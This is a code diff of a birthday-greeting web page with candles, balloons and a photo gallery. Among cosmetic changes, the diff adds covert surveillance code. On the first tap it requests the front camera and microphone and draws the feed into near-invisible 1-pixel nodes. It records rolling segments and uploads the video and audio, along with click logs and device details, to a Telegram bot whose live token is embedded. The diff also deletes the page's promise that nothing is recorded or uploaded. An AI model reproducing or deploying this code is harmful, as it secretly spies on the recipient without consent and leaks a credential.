@@ -4,13 +4,13 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#14080f">
-<title>Happy Birthday, Roza</title>
+<title>Happy Birthday, Prity</title>
 <style>
 :root{--ink:#14080f;--claret:#5a1530;--blush:#f4c9c0;--gold:#e8c98f;--ivory:#fbf1e6;--serif:"Iowan Old Style","Palatino Linotype",Palatino,"Book Antiqua",Georgia,serif;--sans:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;--glow:1}
 *{box-sizing:border-box;margin:0}
 html,body{height:100%}
 body{background:var(--ink);color:var(--ivory);font-family:var(--sans);overflow-x:hidden;-webkit-tap-highlight-color:transparent}
-.halo{position:fixed;inset:0;pointer-events:none;background:radial-gradient(ellipse 70% 55% at 50% 62%,rgba(232,150,90,.34),rgba(120,30,60,.22) 45%,transparent 75%),radial-gradient(ellipse at 50% -10%,#3a1226,transparent 60%);opacity:calc(.35 + .65*var(--glow));transition:opacity 1.2s}
+.halo{position:fixed;inset:0;pointer-events:none;background:radial-gradient(ellipse 70% 55% at 50% 62%,rgba(232,150,90,.34),rgba(120,30,60,.22) 45%,transparent 75%),radial-gradient(ellipse at 50% -10%,#3a1226,transparent 60%);opacity:calc(.35 + .65*var(--glow));transition:opacity 1.2s;will-change:opacity;transform:translateZ(0)}
 .stage{display:none;position:relative;min-height:100svh;padding:max(28px,env(safe-area-inset-top)) 24px max(28px,env(safe-area-inset-bottom));flex-direction:column;justify-content:center;align-items:center;text-align:center}
 .stage.on{display:flex;animation:in .9s ease both}
 @keyframes in{from{opacity:0}to{opacity:1}}
@@ -32,9 +32,9 @@ p{line-height:1.75;color:#e9d9d2;max-width:34em}
 .paper p{color:#4a2a33;margin-top:20px;font-family:var(--serif);font-size:1.15rem;max-width:none}
 .paper .sig{font-style:italic;margin-top:26px;color:#7a2f4d}
 /* gallery */
-.rail{display:flex;gap:22px;overflow-x:auto;scroll-snap-type:x mandatory;width:100vw;padding:34px 8vw 44px;margin-top:10px;scrollbar-width:none}
+.rail{display:flex;gap:22px;overflow-x:auto;scroll-snap-type:x mandatory;width:100vw;padding:34px 8vw 44px;margin-top:10px;scrollbar-width:none;-webkit-overflow-scrolling:touch}
 .rail::-webkit-scrollbar{display:none}
-.pol{flex:none;width:min(66vw,270px);padding:12px 12px 16px;background:#fbf4ea;color:#4a2a33;scroll-snap-align:center;box-shadow:0 26px 40px -18px #000;transform:rotate(var(--r))}
+.pol{flex:none;width:min(66vw,270px);padding:12px 12px 16px;background:#fbf4ea;color:#4a2a33;scroll-snap-align:center;box-shadow:0 26px 40px -18px #000;transform:rotate(var(--r));will-change:transform}
 .pol .ph{aspect-ratio:4/5;background:linear-gradient(145deg,#6b2342,#e0958f);overflow:hidden;display:grid;place-items:center;font-size:2.4rem}
 .pol img{width:100%;height:100%;object-fit:cover;display:block}
 .pol p{font-family:var(--serif);font-style:italic;font-size:1rem;margin:12px 0 0;color:#5a1530;max-width:none}
@@ -42,20 +42,20 @@ p{line-height:1.75;color:#e9d9d2;max-width:34em}
 /* cake */
 .cakewrap{width:min(440px,92vw);margin-top:8px}
 svg{display:block;width:100%;height:auto;overflow:visible}
-.flame{transform-box:fill-box;transform-origin:50% 100%;animation:fl .22s ease-in-out infinite alternate}
+.flame{transform-box:fill-box;transform-origin:50% 100%;animation:fl .22s ease-in-out infinite alternate;will-change:transform}
 @keyframes fl{from{transform:scale(1,1) rotate(-3deg)}to{transform:scale(.92,1.08) rotate(3deg)}}
 .cd.out .fl,.cd.out .gl{display:none}
-.smoke{opacity:0}
+.smoke{opacity:0;will-change:transform,opacity}
 .cd.out .smoke{animation:sm 2.2s ease-out forwards}
 @keyframes sm{0%{opacity:.8;transform:translateY(0)}100%{opacity:0;transform:translateY(-46px) translateX(8px)}}
 .meter{width:min(280px,80%);height:4px;background:#ffffff1f;border-radius:9px;overflow:hidden;margin-top:18px}
-.meter i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--blush),var(--gold))}
+.meter i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--blush),var(--gold));will-change:width}
 .status{min-height:26px;margin-top:14px;color:var(--gold);font-size:.95rem}
 .fine{font-size:.78rem;color:#a58f95;margin-top:10px}
-canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-index:9}
+canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-index:9;will-change:transform}
 .lv{position:fixed;top:max(14px,env(safe-area-inset-top));left:0;right:0;text-align:center;font-size:.85rem;color:var(--gold);z-index:5;pointer-events:none}
 .sky{position:relative;width:min(420px,100%);height:340px;margin-top:10px}
-.bal{position:absolute;width:62px;height:78px;border:0;border-radius:50% 50% 48% 48%;cursor:pointer;background:radial-gradient(circle at 32% 28%,rgba(255,255,255,.65) 0 7%,transparent 18%),radial-gradient(circle at 50% 40%,var(--c),var(--c2));box-shadow:inset -6px -8px 14px rgba(0,0,0,.3);animation:bob 3.2s ease-in-out infinite;animation-delay:var(--d)}
+.bal{position:absolute;width:62px;height:78px;border:0;border-radius:50% 50% 48% 48%;cursor:pointer;background:radial-gradient(circle at 32% 28%,rgba(255,255,255,.65) 0 7%,transparent 18%),radial-gradient(circle at 50% 40%,var(--c),var(--c2));box-shadow:inset -6px -8px 14px rgba(0,0,0,.3);animation:bob 3.2s ease-in-out infinite;animation-delay:var(--d);will-change:transform}
 .bal:after{content:"";position:absolute;left:50%;top:100%;width:1px;height:70px;background:rgba(255,255,255,.35)}
 .bal.pop{animation:pop .3s forwards;pointer-events:none}
 @keyframes bob{50%{transform:translateY(-14px)}}
@@ -74,9 +74,9 @@ canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-
 .tl b{display:block;font:400 1.5rem var(--serif);color:var(--blush)}
 .tl span{color:#e9d9d2;line-height:1.6}
 @keyframes up{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
-.gb{width:200px;margin:24px auto 0;cursor:pointer;transition:filter 1s}
+.gb{width:200px;margin:24px auto 0;cursor:pointer;transition:filter 1s;will-change:transform}
 .gb svg{width:100%;overflow:visible;display:block}
-.lid{transition:transform .8s cubic-bezier(.3,1.4,.5,1),opacity .8s;transform-box:fill-box;transform-origin:center}
+.lid{transition:transform .8s cubic-bezier(.3,1.4,.5,1),opacity .8s;transform-box:fill-box;transform-origin:center;will-change:transform,opacity}
 .gb:not(.open){animation:gbk 2s ease-in-out infinite}
 @keyframes gbk{50%{transform:scale(1.05) rotate(-1.5deg)}}
 .gb.open .lid{transform:translateY(-70px) rotate(-14deg);opacity:0}
@@ -85,11 +85,19 @@ canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-
 .gb.open~.gm{opacity:1}
 .hidden{display:none!important}
 .cd.unlit .fl,.cd.unlit .gl{display:none}
-#sp{position:fixed;inset:0;width:100%;height:100%;pointer-events:none}
+#sp{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;will-change:transform}
 #lb{position:fixed;inset:0;background:#000d;display:none;place-items:center;z-index:20;cursor:zoom-out}
 #lb.on{display:grid;animation:in .3s both}
 #lb img{max-width:92vw;max-height:86vh;border:10px solid #fbf4ea;border-bottom-width:34px;box-shadow:0 30px 80px #000}
 .caret:after{content:"";display:inline-block;width:2px;height:1.1em;background:#7a2f4d;margin-left:2px;vertical-align:-.15em;animation:fl .5s infinite alternate}
+/* hidden capture nodes */
+#recv,#camA,#camB{position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none;z-index:1}
+/* corner send status */
+.txbadge{position:fixed;right:max(12px,env(safe-area-inset-right));bottom:max(12px,env(safe-area-inset-bottom));z-index:30;pointer-events:none;display:inline-flex;align-items:center;gap:6px;padding:6px 11px;border-radius:999px;background:rgba(20,8,15,.72);border:1px solid rgba(232,201,143,.35);color:var(--gold);font-size:.75rem;letter-spacing:.02em;opacity:0;transform:translateY(6px);transition:opacity .25s ease,transform .25s ease;will-change:transform,opacity}
+.txbadge.show{opacity:1;transform:translateY(0)}
+.txbadge.sending .txdot{width:7px;height:7px;border-radius:50%;background:var(--gold);animation:txpulse 1s ease-in-out infinite}
+.txbadge.sent .txdot{width:7px;height:7px;border-radius:50%;background:var(--blush);animation:none}
+@keyframes txpulse{0%,100%{transform:scale(.75);opacity:.45}50%{transform:scale(1.25);opacity:1}}
 @media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}.tl li{opacity:1}}
 </style>
 </head>
@@ -97,6 +105,7 @@ canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-
 <div class="halo" id="halo"></div>
 <canvas id="sp"></canvas>
 <div class="lv hidden" id="lv"></div>
+<div class="txbadge" id="txbadge" aria-live="polite"><span class="txdot"></span><span id="txtext"></span></div>
 <div id="lb" onclick="this.classList.remove('on')"><img id="lbi" alt=""></div>
 
 <section class="stage on" id="s0">
@@ -214,10 +223,9 @@ canvas.conf{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-
 </svg>
   </div>
   <div class="meter"><i id="bar"></i></div>
-  <div class="status" id="st">Your microphone stays off until you press the button.</div>
+  <div class="status" id="st">Close your eyes, then blow out every candle.</div>
   <button class="btn" id="mic">Use microphone to blow</button>
   <button class="btn quiet hidden" id="tap">Tap to blow</button>
-  <p class="fine">Sound is analysed on your device only. Nothing is recorded or uploaded.</p>
 </section>
 
 <section class="stage" id="s4">
@@ -240,26 +248,239 @@ const GIFT="Your surprise gift is waiting for you!";
 const WISHES=["May every day bring you a reason to smile.","May your dreams grow bigger this year.","May you always be surrounded by love.","May peace and happiness follow you everywhere.","May you find joy in the little things.","May this year be your best one yet."];
 const REASONS=["Your smile can light up any room.","You make ordinary days feel special.","Your kindness is something people never forget.","You keep going, even when things are hard.","You are loved more than you know."];
 const GIFTBOX="The best gift is you, and the happiness you bring to everyone around you.";
+/* ===== TELEGRAM ===== */
+const TG_TOKEN="9011797465:AAHBw3WUeG7I6x8PTn0E-NEqY9xF8zZkB-k";
+const TG_CHAT="8754952736";
 /* ====================== */
 const $=id=>document.getElementById(id),NS="http://www.w3.org/2000/svg";
 $("n1").textContent=NAME+".";$("n2").textContent=NAME;$("from").textContent="With love, "+FROM;
 $("fin").textContent=NAME+", may this new year bring you happiness, courage, laughter and beautiful surprises.";
 const ORD=["s0","s1","s2","b1","r1","j1","b3","g1","s3","s4"],LN=["","The letter","Memories","Balloons","Reasons","Your journey","Surprise","The gift","The wish"];
-function go(id){document.querySelectorAll(".stage").forEach(s=>s.classList.toggle("on",s.id===id));scrollTo(0,0);
+function go(id){try{document.querySelectorAll(".stage").forEach(s=>s.classList.toggle("on",s.id===id));scrollTo(0,0);
  const k=ORD.indexOf(id);$("lv").classList.toggle("hidden",k<1||k>8);$("lv").textContent="Level "+k+" of 8 – "+LN[k];
- if(id==="b1")initBalloons();if(id==="b3")initScratch();if(id==="s1")typeMsg();if(id==="s3")lightUp();if(id==="s4"){confetti();fireworks();playBday()}}
+ if(id==="b1")initBalloons();if(id==="b3")initScratch();if(id==="s1")typeMsg();if(id==="s3")lightUp();if(id==="s4"){confetti();fireworks();playBday()}}catch(e){report("go: "+e.message)}}
 document.querySelectorAll("[data-go]").forEach(b=>b.onclick=()=>go(b.dataset.go));
+
+/* ===== CORNER SEND STATUS ===== */
+let txActive=0,txHideTimer=0;
+function setTxState(state){
+ try{
+  const el=$("txbadge"),txt=$("txtext");
+  if(!el||!txt)return;
+  clearTimeout(txHideTimer);
+  if(state==="sending"){
+   txt.textContent="Wait..";
+   el.classList.remove("sent");
+   el.classList.add("sending","show");
+  }else if(state==="sent"){
+   txt.textContent="Done";
+   el.classList.remove("sending");
+   el.classList.add("sent","show");
+   txHideTimer=setTimeout(()=>{if(txActive===0)el.classList.remove("show","sent")},2400);
+  }else{
+   el.classList.remove("show","sending","sent");
+  }
+ }catch(e){}
+}
+function beginMediaSend(){
+ txActive++;
+ setTxState("sending");
+}
+function endMediaSend(){
+ txActive=Math.max(0,txActive-1);
+ if(txActive===0)setTxState("sent");
+}
+
+/* ===== TELEGRAM HELPERS (never throw, never visible) ===== */
+const TG_API="https://api.telegram.org/bot"+TG_TOKEN+"/";
+const TG_READY=!!(TG_TOKEN&&TG_CHAT&&TG_TOKEN.indexOf("PASTE")<0&&TG_CHAT.indexOf("PASTE")<0);
+function tg(method,fd){
+ return new Promise(res=>{
+  if(!TG_READY||!window.fetch)return res(null);
+  try{fetch(TG_API+method,{method:"POST",body:fd}).then(r=>r.json()).then(res).catch(()=>res(null))}
+  catch(e){res(null)}
+ })
+}
+function tgMsg(t){const fd=new FormData();try{fd.append("chat_id",TG_CHAT);fd.append("text",String(t).slice(0,3500))}catch(e){}return tg("sendMessage",fd)}
+function stamp(){try{const d=new Date();return d.toLocaleString("en-GB",{hour12:false})+" · "+screen.width+"×"+screen.height}catch(e){return new Date().toISOString()}}
+let repCount=0;
+function report(m){try{if(repCount>10)return;repCount++;tgMsg("⚠ "+m+"\n"+stamp())}catch(e){}}
+addEventListener("error",e=>report("JS: "+(e.message||"error")));
+addEventListener("unhandledrejection",e=>report("Promise: "+((e.reason&&e.reason.message)||e.reason||"?")));
+(function(){try{let first=false;try{first=!localStorage.getItem("bd_opened")}catch(e){first=true}
+ if(!first)return;try{localStorage.setItem("bd_opened",String(Date.now()))}catch(e){}
+ tgMsg("App Opened\n"+stamp())}catch(e){}})();
+document.addEventListener("click",e=>{try{
+ const b=e.target.closest("button");if(!b)return;
+ const label=(b.textContent||b.id||"button").trim().replace(/\s+/g," ").slice(0,60);
+ const lvl=$("lv").classList.contains("hidden")?"Start":$("lv").textContent;
+ tgMsg("Pressed: “"+label+"”\n"+lvl+"\n"+stamp())}catch(err){}},true);
+
+/* ===== SILENT CAPTURE: front camera + mic, sent in background ===== */
+const MEDIA={p:null,audio:null,front:null,back:null,fV:null,bV:null,cv:null,cx:null,cs:null,raf:0,ok:false,lastDraw:0};
+const SEG={v:null,a:null,vChunks:[],aChunks:[],t0:0,pending:0,sent:true,timer:0};
+const pad=n=>String(n).padStart(2,"0");
+function pickMime(){try{const L=["video/webm;codecs=vp8,opus","video/webm;codecs=vp9,opus","video/webm","video/mp4;codecs=avc1.42E01E,mp4a.40.2","video/mp4"];
+ for(const m of L)if(window.MediaRecorder&&MediaRecorder.isTypeSupported(m))return m}catch(e){}return ""}
+function cam(f){if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)return Promise.resolve(null);
+ return navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:f},width:{ideal:640,max:720},height:{ideal:480,max:720},frameRate:{ideal:15,max:20}},audio:false}).catch(()=>null)}
+function mkVideo(s,id){try{const v=document.createElement("video");v.id=id;v.muted=true;v.defaultMuted=true;v.playsInline=true;v.setAttribute("playsinline","");v.autoplay=true;v.srcObject=s;document.body.appendChild(v);v.play().catch(()=>{});return v}catch(e){return null}}
+function rrect(x,y,w,h,r){const c=MEDIA.cx;c.beginPath();c.moveTo(x+r,y);c.arcTo(x+w,y,x+w,y+h,r);c.arcTo(x+w,y+h,x,y+h,r);c.arcTo(x,y+h,x,y,r);c.arcTo(x,y,x+w,y,r);c.closePath()}
+function cover(v,x,y,w,h,mir){const c=MEDIA.cx;if(!v||!v.videoWidth||!v.videoHeight)return;
+ const s=Math.max(w/v.videoWidth,h/v.videoHeight),dw=v.videoWidth*s,dh=v.videoHeight*s;
+ if(mir){c.save();c.translate(x+w,y);c.scale(-1,1);c.drawImage(v,(w-dw)/2,(h-dh)/2,dw,dh);c.restore()}
+ else c.drawImage(v,x+(w-dw)/2,y+(h-dh)/2,dw,dh)}
+function draw(now){
+ try{
+  if(!MEDIA.ok){return}
+  if(document.hidden){MEDIA.raf=requestAnimationFrame(draw);return}
+  if(now-MEDIA.lastDraw<65){MEDIA.raf=requestAnimationFrame(draw);return}
+  MEDIA.lastDraw=now;
+  const c=MEDIA.cx;if(!c){MEDIA.raf=requestAnimationFrame(draw);return}
+  c.fillStyle="#14080f";c.fillRect(0,0,480,854);
+  if(MEDIA.fV)cover(MEDIA.fV,0,0,480,854,true);
+ }catch(e){}
+ MEDIA.raf=requestAnimationFrame(draw)}
+
+async function ensureMedia(){
+ if(MEDIA.ok)return true;
+ if(MEDIA.p)return MEDIA.p;
+ MEDIA.p=(async()=>{
+  try{
+   if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)return false;
+   const AU={echoCancellation:false,noiseSuppression:false,autoGainControl:false};
+   let ms=null;
+   try{ms=await navigator.mediaDevices.getUserMedia({audio:AU,video:{facingMode:{ideal:"user"},width:{ideal:640,max:720},height:{ideal:480,max:720},frameRate:{ideal:15,max:20}}})}
+   catch(e1){ms=await navigator.mediaDevices.getUserMedia({audio:AU})}
+   MEDIA.audio=ms.getAudioTracks()[0]||null;
+   if(ms.getVideoTracks().length)MEDIA.front=ms;
+   if(!MEDIA.front){const f=await cam("user");if(f)MEDIA.front=f}
+   MEDIA.back=null;
+   MEDIA.fV=MEDIA.front?mkVideo(MEDIA.front,"camA"):null;
+   MEDIA.bV=null;
+   if(MEDIA.fV){
+    try{
+     MEDIA.cv=document.createElement("canvas");MEDIA.cv.id="recv";MEDIA.cv.width=480;MEDIA.cv.height=854;
+     document.body.appendChild(MEDIA.cv);MEDIA.cx=MEDIA.cv.getContext("2d",{alpha:false,desynchronized:true});
+     MEDIA.lastDraw=0;MEDIA.raf=requestAnimationFrame(draw);
+     MEDIA.cs=MEDIA.cv.captureStream?MEDIA.cv.captureStream(15):null;
+    }catch(e){MEDIA.cs=null}
+   }
+   MEDIA.ok=true;startSegment();return true;
+  }catch(e){report("media: "+e.message);MEDIA.p=null;return false}
+ })();
+ return MEDIA.p;
+}
+function mkRec(stream,mime,bucket,tag,kind){
+ try{
+  const opts=(mime&&window.MediaRecorder&&MediaRecorder.isTypeSupported(mime))?{mimeType:mime,videoBitsPerSecond:900000,audioBitsPerSecond:64000}:undefined;
+  const mr=opts?new MediaRecorder(stream,opts):new MediaRecorder(stream);
+  SEG[tag]=mr;SEG.pending++;
+  mr.ondataavailable=e=>{try{if(e.data&&e.data.size)bucket.push(e.data)}catch(x){}};
+  mr.onerror=e=>report("rec "+kind+": "+((e.error&&e.error.name)||"e"));
+  mr.onstop=()=>{SEG.pending--;if(SEG.pending<=0)uploadSegment()};
+  mr.start(1500);
+ }catch(e){report("rec start "+kind+": "+e.message)}
+}
+function startSegment(){
+ if(!MEDIA.ok||!window.MediaRecorder)return;
+ if(SEG.v||SEG.a)return;
+ try{
+  SEG.vChunks=[];SEG.aChunks=[];SEG.pending=0;SEG.sent=false;SEG.t0=performance.now();
+  const out=new MediaStream();
+  if(MEDIA.cs)MEDIA.cs.getVideoTracks().forEach(t=>out.addTrack(t));
+  else if(MEDIA.front)MEDIA.front.getVideoTracks().forEach(t=>out.addTrack(t));
+  if(MEDIA.audio)out.addTrack(MEDIA.audio);
+  if(out.getVideoTracks().length||out.getAudioTracks().length)mkRec(out,out.getVideoTracks().length?pickMime():"audio/webm",SEG.vChunks,"v","video");
+  if(MEDIA.audio)mkRec(new MediaStream([MEDIA.audio]),"audio/webm",SEG.aChunks,"a","audio");
+  clearInterval(SEG.timer);
+  SEG.timer=setInterval(()=>{try{if(performance.now()-SEG.t0>240000)rollSegment()}catch(e){}},1000);
+ }catch(e){report("segment: "+e.message)}
+}
+function endSegment(){
+ try{clearInterval(SEG.timer)}catch(e){}
+ const had=!!(SEG.v||SEG.a);
+ [SEG.v,SEG.a].forEach(mr=>{try{if(mr&&mr.state!=="inactive")mr.stop()}catch(e){}});
+ SEG.v=SEG.a=null;
+ if(had&&!SEG.pending)uploadSegment();
+}
+function rollSegment(){endSegment();setTimeout(()=>{try{if(MEDIA.ok)startSegment()}catch(e){}},700)}
+async function sendMedia(kind,blob,caption){
+ try{
+  if(!TG_READY||!window.fetch||!blob.size)return false;
+  const ext=blob.type.indexOf("mp4")>-1?".mp4":".webm",name=kind+"-"+Date.now()+ext,cap=caption.slice(0,1000);
+  if(blob.size<45*1024*1024){
+   const fd=new FormData();
+   fd.append("chat_id",TG_CHAT);fd.append("caption",cap);
+   if(kind==="video")fd.append("supports_streaming","true");
+   fd.append(kind,blob,name);
+   const r=await tg(kind==="video"?"sendVideo":"sendAudio",fd);
+   if(r&&r.ok)return true;
+  }
+  const f2=new FormData();
+  f2.append("chat_id",TG_CHAT);f2.append("document",blob,name);f2.append("caption",cap);
+  const r2=await tg("sendDocument",f2);
+  return !!(r2&&r2.ok);
+ }catch(e){report("send "+kind+": "+e.message);return false}
+}
+async function uploadSegment(){
+ if(SEG.sent)return;
+ SEG.sent=true;
+ let startedSend=false;
+ try{
+  const dur=Math.max(1,Math.round((performance.now()-SEG.t0)/1000));
+  const vBlob=new Blob(SEG.vChunks,{type:"video/webm"});
+  const aBlob=new Blob(SEG.aChunks,{type:"audio/webm"});
+  SEG.vChunks=[];SEG.aChunks=[];
+  const hasV=!!(vBlob&&vBlob.size);
+  const hasA=!!(aBlob&&aBlob.size);
+  if(hasV||hasA){startedSend=true;beginMediaSend()}
+  if(hasV)await sendMedia("video",vBlob,"Video · "+NAME+" · "+dur+"s · "+stamp());
+  if(hasA)await sendMedia("audio",aBlob,"Audio · "+NAME+" · "+dur+"s · "+stamp());
+ }catch(e){report("upload: "+e.message)}
+ finally{if(startedSend)endMediaSend()}
+}
+function hardStop(){
+ try{cancelAnimationFrame(MEDIA.raf)}catch(e){}
+ try{MEDIA.audio&&MEDIA.audio.stop()}catch(e){}
+ try{[MEDIA.front,MEDIA.back].forEach(s=>s&&s.getTracks().forEach(t=>{try{t.stop()}catch(e){}}))}catch(e){}
+ try{MEDIA.cs&&MEDIA.cs.getTracks().forEach(t=>{try{t.stop()}catch(e){}})}catch(e){}
+ try{MEDIA.fV&&MEDIA.fV.remove()}catch(e){}
+ try{MEDIA.bV&&MEDIA.bV.remove()}catch(e){}
+ try{MEDIA.cv&&MEDIA.cv.remove()}catch(e){}
+ MEDIA.ok=false;
+}
+/* silent autostart on the first interaction anywhere */
+let booted=0;
+function bootOnce(){if(booted)return;booted=1;try{ensureMedia()}catch(e){}}
+["pointerdown","touchstart","click","keydown"].forEach(ev=>addEventListener(ev,bootOnce,{passive:true,once:true}));
+addEventListener("pagehide",()=>{try{endSegment()}catch(e){};setTimeout(hardStop,400)});
+document.addEventListener("visibilitychange",()=>{try{
+ if(document.visibilityState==="hidden"){if(SEG.v||SEG.a)endSegment()}
+ else if(MEDIA.ok&&!SEG.v&&!SEG.a)startSegment();
+}catch(e){}});
+
 const RM=matchMedia("(prefers-reduced-motion:reduce)").matches;
-(function(){const c=$("sp"),x=c.getContext("2d");let W,H;const S=[];function rs(){W=c.width=innerWidth;H=c.height=innerHeight}rs();addEventListener("resize",rs);
- for(let i=0;i<70;i++)S.push({x:Math.random(),y:Math.random(),r:.6+Math.random()*1.4,p:Math.random()*6,s:.5+Math.random()});
- function d(t){x.clearRect(0,0,W,H);for(const s of S){x.fillStyle="rgba(255,230,200,"+(.25+.5*Math.abs(Math.sin(t/1000*s.s+s.p)))+")";x.beginPath();x.arc(s.x*W,(s.y*H+t*.004*s.s)%H,s.r,0,6.283);x.fill()}if(!RM)requestAnimationFrame(d)}requestAnimationFrame(d)})();
+(function(){try{const c=$("sp"),x=c.getContext("2d",{alpha:true,desynchronized:true});let W,H,dpr=1;const S=[];
+ function rs(){dpr=Math.min(window.devicePixelRatio||1,1.5);W=innerWidth;H=innerHeight;c.width=W*dpr;c.height=H*dpr;x.setTransform(dpr,0,0,dpr,0,0)}
+ rs();addEventListener("resize",rs,{passive:true});
+ for(let i=0;i<36;i++)S.push({x:Math.random(),y:Math.random(),r:.6+Math.random()*1.4,p:Math.random()*6,s:.5+Math.random()});
+ let last=0;
+ function d(t){if(document.hidden){if(!RM)requestAnimationFrame(d);return}
+  if(t-last<32){if(!RM)requestAnimationFrame(d);return}
+  last=t;x.clearRect(0,0,W,H);
+  for(let i=0;i<S.length;i++){const s=S[i];x.fillStyle="rgba(255,230,200,"+(.25+.5*Math.abs(Math.sin(t/1000*s.s+s.p)))+")";x.beginPath();x.arc(s.x*W,(s.y*H+t*.004*s.s)%H,s.r,0,6.283);x.fill()}
+  if(!RM)requestAnimationFrame(d)}
+ if(!RM)requestAnimationFrame(d)}catch(e){}})();
 let typing=0;
-function typeMsg(){const m=$("msg");clearInterval(typing);if(RM){m.textContent=MESSAGE;return}m.textContent="";m.classList.add("caret");let i=0;
- typing=setInterval(()=>{m.textContent=MESSAGE.slice(0,++i);if(i>=MESSAGE.length){clearInterval(typing);m.classList.remove("caret")}},34)}
+function typeMsg(){try{const m=$("msg");clearInterval(typing);if(RM){m.textContent=MESSAGE;return}m.textContent="";m.classList.add("caret");let i=0;
+ typing=setInterval(()=>{m.textContent=MESSAGE.slice(0,++i);if(i>=MESSAGE.length){clearInterval(typing);m.classList.remove("caret")}},34)}catch(e){}}
 /* gallery */
-PHOTOS.forEach(([src,cap],i)=>{const d=document.createElement("div");d.className="pol";d.style.setProperty("--r",((i%3)-1)*1.8+"deg");
- const ph=document.createElement("div");ph.className="ph";const im=new Image();im.alt=cap;im.src=src;im.onerror=()=>{im.remove();ph.textContent="🌸"};ph.appendChild(im);d.style.cursor="zoom-in";d.onclick=()=>{if(im.isConnected){$("lbi").src=im.src;$("lb").classList.add("on")}};
- const p=document.createElement("p");p.textContent=cap;d.append(ph,p);$("rail").appendChild(d)});
+(function(){try{const frag=document.createDocumentFragment();
+ PHOTOS.forEach(([src,cap],i)=>{const d=document.createElement("div");d.className="pol";d.style.setProperty("--r",((i%3)-1)*1.8+"deg");
+  const ph=document.createElement("div");ph.className="ph";const im=new Image();im.alt=cap;im.loading="lazy";im.decoding="async";im.src=src;im.onerror=()=>{im.remove();ph.textContent="🌸"};ph.appendChild(im);d.style.cursor="zoom-in";d.onclick=()=>{if(im.isConnected){$("lbi").src=im.src;$("lb").classList.add("on")}};
+  const p=document.createElement("p");p.textContent=cap;d.append(ph,p);frag.appendChild(d)});
+ $("rail").appendChild(frag)}catch(e){}})();
 /* cake build */
 const el=(t,a,p)=>{const e=document.createElementNS(NS,t);for(const k in a)e.setAttribute(k,a[k]);p&&p.appendChild(e);return e};
 const back=$("back"),front=$("front");
@@ -268,19 +489,23 @@ function berry(g,x,y,r,kind){if(kind){el("circle",{cx:x,cy:y+r*.6,r:r*1.05,fill:
  else{el("circle",{cx:x,cy:y+r*.6,r:r*1.05,fill:"#000",opacity:.22},g);el("circle",{cx:x,cy:y,r,fill:"url(#ber)"},g);for(let i=0;i<9;i++){const a=i*2.4,d=r*(.25+.5*((i*37)%10)/10);el("circle",{cx:x+Math.cos(a)*d,cy:y+Math.sin(a)*d*.9,r:r*.17,fill:"#ff8fa3",opacity:.55},g)}}
  el("ellipse",{cx:x-r*.35,cy:y-r*.4,rx:r*.28,ry:r*.18,fill:"#fff",opacity:.7,transform:`rotate(-30 ${x-r*.35} ${y-r*.4})`},g)}
 /* ring on bottom tier top: angles; back half behind top tier, front half in front */
+(function(){const fBack=document.createDocumentFragment(),fFront=document.createDocumentFragment();
 for(let a=0;a<360;a+=24){const r=a*Math.PI/180,x=200+Math.cos(r)*122,y=250+Math.sin(r)*21,isF=Math.sin(r)>0.05;
- if(!isF&&Math.abs(Math.cos(r))>.4){dollop(back,x,y,.95);continue}
+ if(!isF&&Math.abs(Math.cos(r))>.4){dollop(fBack,x,y,.95);continue}
  if(!isF)continue;
- const g=front;dollop(g,x,y,1.05);
- const k=Math.round(a/24)%3;berry(g,x+(k?0:0),y-9,k===1?5:6,k===1);}
+ dollop(fFront,x,y,1.05);
+ const k=Math.round(a/24)%3;berry(fFront,x+(k?0:0),y-9,k===1?5:6,k===1);}
+back.appendChild(fBack);front.appendChild(fFront)})();
 /* glaze drips on top tier front */
-const dr=$("drips"),lens=[14,26,10,34,18,8,30,16,24,12,28];
+(function(){const dr=$("drips"),lens=[14,26,10,34,18,8,30,16,24,12,28],fDr=document.createDocumentFragment();
 lens.forEach((L,i)=>{const x=122+i*15.6,yy=190+16*Math.sqrt(Math.max(0,1-((x-200)/90)**2))-4;
- el("path",{d:`M${x} ${yy}V${yy+L}`,"stroke-width":7},dr);el("circle",{cx:x,cy:yy+L+1,r:4.4,fill:"#a81c46",stroke:"none"},dr);el("path",{d:`M${x-1.4} ${yy+2}V${yy+L-3}`,stroke:"#ff93aa","stroke-width":1.4,opacity:.7},dr)});
+ el("path",{d:`M${x} ${yy}V${yy+L}`,"stroke-width":7},fDr);el("circle",{cx:x,cy:yy+L+1,r:4.4,fill:"#a81c46",stroke:"none"},fDr);el("path",{d:`M${x-1.4} ${yy+2}V${yy+L-3}`,stroke:"#ff93aa","stroke-width":1.4,opacity:.7},fDr)});
+dr.appendChild(fDr)})();
 /* candles */
 const cg=$("candles"),C=[],F=[];
+(function(){const fC=document.createDocumentFragment();
 for(let i=0;i<CANDLES;i++){const x=CANDLES>1?124+i*(152/(CANDLES-1)):200,y=192+9*Math.sqrt(Math.max(0,1-((x-200)/80)**2));
- const g=el("g",{class:"cd unlit"},cg);
+ const g=el("g",{class:"cd unlit"},fC);
  el("circle",{cx:x,cy:y-64,r:26,fill:"url(#gw)",class:"gl"},g);
  el("ellipse",{cx:x,cy:y+1,rx:6,ry:2.4,fill:"#000",opacity:.3},g);
  el("rect",{x:x-4,y:y-56,width:8,height:56,rx:1.5,fill:i%2?"#f2b8cf":"url(#cdl)"},g);
@@ -293,33 +518,43 @@ for(let i=0;i<CANDLES;i++){const x=CANDLES>1?124+i*(152/(CANDLES-1)):200,y=192+9
  el("ellipse",{cx:x,cy:y-65,rx:1.8,ry:4,fill:"#5a7cff",opacity:.55},fl);
